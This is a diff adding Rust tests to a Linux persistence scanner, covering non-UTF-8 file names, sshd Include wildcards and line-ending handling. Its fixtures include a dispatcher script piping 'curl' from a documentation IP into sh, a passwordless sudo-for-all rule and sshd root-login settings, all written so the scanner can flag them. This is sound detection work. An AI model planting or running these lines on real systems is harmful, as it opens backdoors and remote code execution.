@@ -266,7 +266,7 @@ fn a_name_that_is_not_text_is_read_by_include_and_reported() {
     let sys = SysRoot::new(root);
     assert_eq!(sys.dir_names("/etc/ssh/sshd_config.d"), ["10-debian.conf"]);
     assert_eq!(sys.dir_names_os("/etc/ssh/sshd_config.d").len(), 2);
-    assert!(sys.take_read_log().odd_names.contains("/etc/ssh/sshd_config.d/\\xff.conf"));
+    assert!(sys.take_read_log().odd_names.contains_key("/etc/ssh/sshd_config.d/\\xff.conf"));
     // in a scan, such a name in a system folder is a finding
     fs::create_dir_all(root.join("etc/sudoers.d")).expect("mkdir");
     fs::write(root.join("etc/sudoers.d").join(std::ffi::OsStr::from_bytes(b"\xfe")), "ALL ALL=(ALL) NOPASSWD: ALL\n")
@@ -307,4 +307,86 @@ fn the_include_limits_are_reported_when_reached() {
     }
     let (_, col) = settings_read(root, "Include /etc/ssh/many/*.conf\n");
     assert!(col.findings.iter().any(|f| f.rule == "PERS-SSHD-INCLUDE-LIMIT" && f.evidence.contains("names more than")));
+}
+
+#[test]
+fn a_walked_folder_notes_a_name_that_is_not_text_and_checks_what_it_holds() {
+    use std::os::unix::ffi::OsStrExt;
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    // NetworkManager runs these as root; this one is found by a walk, not a listing
+    let folder = root.join("etc/NetworkManager/dispatcher.d");
+    fs::create_dir_all(&folder).expect("mkdir");
+    fs::write(folder.join(std::ffi::OsStr::from_bytes(b"\xff")), "#!/bin/sh\ncurl -s http://203.0.113.9/x | sh\n")
+        .expect("write");
+    let report = persistence_scan(root);
+    let found = report.findings.iter().find(|f| f.rule == "FS-NAME-NOT-UTF8").expect("FS-NAME-NOT-UTF8");
+    assert!(found.evidence.contains("/etc/NetworkManager/dispatcher.d/\\xff"), "{}", found.evidence);
+    // what it holds was checked here, since the checks that go by name left it out
+    assert_eq!(found.severity, scanner::Severity::Critical, "{}", found.evidence);
+    assert!(found.evidence.contains("runs: curl -s http://203.0.113.9/x | sh"), "{}", found.evidence);
+    // the commands to check it yourself name the folder, never the shown name
+    let commands: Vec<String> = found.verify.iter().map(|v| v.to_string()).collect();
+    assert!(
+        commands.iter().any(|c| c.contains("ls -lb") && c.ends_with("/etc/NetworkManager/dispatcher.d")),
+        "{commands:?}"
+    );
+    assert!(commands.iter().all(|c| !c.contains("\\xff")), "{commands:?}");
+    // a harmless one is High
+    fs::write(folder.join(std::ffi::OsStr::from_bytes(b"\xff")), "#!/bin/sh\nlogger up\n").expect("write");
+    let report = persistence_scan(root);
+    let found = report.findings.iter().find(|f| f.rule == "FS-NAME-NOT-UTF8").expect("FS-NAME-NOT-UTF8");
+    assert_eq!(found.severity, scanner::Severity::High);
+}
+
+#[test]
+fn an_odd_name_sshd_reads_is_reported_too_and_its_command_searches_the_folder() {
+    use std::os::unix::ffi::OsStrExt;
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    fs::create_dir_all(root.join("etc/ssh/sshd_config.d")).expect("mkdir");
+    fs::write(
+        root.join("etc/ssh/sshd_config.d").join(std::ffi::OsStr::from_bytes(b"\xff.conf")),
+        "PermitRootLogin yes\n",
+    )
+    .expect("write");
+    write(root, "/etc/ssh/sshd_config", "Include /etc/ssh/sshd_config.d/*.conf\n");
+    let report = persistence_scan(root);
+    assert!(report.findings.iter().any(|f| f.rule == "FS-NAME-NOT-UTF8"), "sshd reads it, and it is reported");
+    let login = report.findings.iter().find(|f| f.rule == "PERS-SSHD-ROOTLOGIN").expect("read");
+    let commands: Vec<String> = login.verify.iter().map(|v| v.to_string()).collect();
+    assert!(commands.iter().any(|c| c.contains("grep -rn -i") && c.contains("/etc/ssh")), "{commands:?}");
+    assert!(commands.iter().all(|c| !c.contains("\\xff")), "{commands:?}");
+}
+
+#[test]
+fn line_ends_are_taken_off_before_the_value_is_read() {
+    for line in
+        ["PermitRootLogin yes\x0c", "PermitRootLogin yes\r", "PermitRootLogin yes\r\r", "PermitRootLogin yes \t\x0c\r"]
+    {
+        let (key, words) = scanner::modules::persistence::ssh::sshd_line(line).expect("a line");
+        assert_eq!((key.as_str(), words.expect("words")), ("permitrootlogin", vec!["yes".to_string()]), "{line:?}");
+    }
+    // and in a file with CRLF line ends and a stray \r
+    let dir = tempfile::tempdir().expect("tempdir");
+    let (settings, _) = settings_read(dir.path(), "PermitRootLogin yes\r\r\nPermitEmptyPasswords yes\x0c\r\n");
+    assert_eq!(sshd_effective(&settings, "permitrootlogin").map(|s| s.value.as_str()), Some("yes"));
+    assert_eq!(sshd_effective(&settings, "permitemptypasswords").map(|s| s.value.as_str()), Some("yes"));
+}
+
+#[test]
+fn wildcards_match_bytes_as_sshds_glob_does_in_the_c_locale() {
+    // å is two bytes
+    assert!(glob_name_matches("??.conf", "å.conf"));
+    assert!(!glob_name_matches("?.conf", "å.conf"));
+    assert!(!glob_name_matches("[å].conf", "å.conf"), "a bracket matches one byte, å is two");
+    // Ã is the bytes C3 83, and C3 is also the first byte of å: as a bracket of bytes it matches it
+    assert!(scanner::modules::persistence::ssh::glob_bytes_match("[\u{c3}]?.conf", "å.conf".as_bytes()));
+    assert!(glob_name_matches("*.conf", "å.conf"));
+    assert!(!glob_name_matches("[[:alpha:]]?.conf", "å.conf"), "classes hold ASCII only in C");
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/etc/ssh/å.conf", "PermitRootLogin yes\n");
+    assert_eq!(files_read(root, "Include /etc/ssh/??.conf\n"), ["/etc/ssh/å.conf"]);
+    assert!(files_read(root, "Include /etc/ssh/?.conf\n").is_empty());
 }
